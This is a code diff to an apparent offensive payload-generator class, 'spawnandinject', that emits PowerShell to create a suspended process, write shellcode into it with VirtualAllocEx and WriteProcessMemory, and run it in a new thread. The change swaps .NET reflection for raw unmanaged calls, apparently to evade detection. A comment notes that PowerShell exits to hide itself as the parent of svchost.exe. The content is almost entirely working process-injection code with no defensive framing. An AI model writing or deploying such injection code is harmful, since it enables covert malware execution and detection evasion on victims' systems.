@@ -24,16 +24,16 @@ class spawnandinject:
         return Template("""
     {transformers}
 
-    $startupInformationType =  $assemblies | Get-Type 'System.dll' 'Microsoft.Win32.NativeMethods+STARTUPINFO'
-    $processInformationType =  $assemblies | Get-Type 'System.dll' 'Microsoft.Win32.SafeNativeMethods+PROCESS_INFORMATION'
-    $startupInformation = $startupInformationType.GetConstructors().Invoke($null)
-    $processInformation = $processInformationType.GetConstructors().Invoke($null)
-    $CreateProcess = $nativeMethodsType.GetMethod("CreateProcess")
-    $cmd = [System.Text.StringBuilder]::new("$target")
-    $result = $CreateProcess.Invoke($null, @($null, $cmd, $null, $null, $false, 0x4, [IntPtr]::Zero, $null, $startupInformation, $processInformation))
+    $startupInformation = [System.Runtime.InteropServices.Marshal]::AllocHGlobal(104)
+    $processInformation = [System.Runtime.InteropServices.Marshal]::AllocHGlobal(24)
+    {RtlZeroMemory}($startupInformation, 104)
+    {RtlZeroMemory}($processInformation, 24)
+    [System.Runtime.InteropServices.Marshal]::WriteInt32($startupInformation, 104)
+    $cmd = [System.Runtime.InteropServices.Marshal]::StringToHGlobalUni("$target")
+    $result = {CreateProcessW}([IntPtr]::Zero, $cmd, [IntPtr]::Zero, [IntPtr]::Zero, $false, 0x4, [IntPtr]::Zero, [IntPtr]::Zero, $startupInformation, $processInformation)
 
     # Obtain the required handles from the PROCESS_INFORMATION structure
-    $hProcess = $processInformation.hProcess
+    $hProcess = [System.Runtime.InteropServices.Marshal]::ReadIntPtr($processInformation)
 
     $address = {VirtualAllocEx}($hProcess, [IntPtr]::Zero, $shellcode.Length, 0x3000, 0x4)
     {WriteProcessMemory}($hProcess, $address, $shellcode, $shellcode.Length, [IntPtr]::Zero)
@@ -44,6 +44,9 @@ class spawnandinject:
     {WaitForSingleObject}($thread, 500)
     {CloseHandle}($thread)
 
+    [System.Runtime.InteropServices.Marshal]::FreeHGlobal($startupInformation)
+    [System.Runtime.InteropServices.Marshal]::FreeHGlobal($processInformation)
+    [System.Runtime.InteropServices.Marshal]::FreeHGlobal($cmd)
     # Close powershell to remove it as the parent of svchost.exe
     exit
 """).safe_substitute(target=self.target, memoryPermission=self.memoryPermission)
